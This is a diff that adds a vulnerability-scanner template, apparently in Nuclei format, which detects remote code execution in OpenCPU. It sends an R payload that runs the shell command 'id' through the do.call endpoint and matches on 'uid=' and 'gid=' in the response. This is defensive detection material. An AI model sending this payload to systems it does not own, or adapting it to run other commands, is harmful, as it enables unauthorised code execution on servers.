@@ -1,0 +1,43 @@
+id: opencpu-rce
+name: OpenCPU - Remote Code Execution
+author: wa1tf0rme
+severity: critical
+description: Check for remote code execution via OpenCPU was conducted.
+tags:
+- rce
+- opencpu
+- oss
+- vuln
+- nuclei
+references:
+- https://pulsesecurity.co.nz/articles/R-Shells
+- https://github.com/opencpu/opencpu/
+info:
+  cwe-id: CWE-78
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /ocpu/library/base/R/do.call/json
+  headers:
+    Content-Type: application/x-www-form-urlencoded
+  body: 'what=function(x){  return(system(paste(''id''), intern %3d T))}&args={}
+
+    '
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - uid=
+    - gid=
+  - type: status
+    status:
+    - 201
+  extractors:
+  - type: regex
+    group: 1
+    regex:
+    - (?-ms:\(([a-z-]+)\))
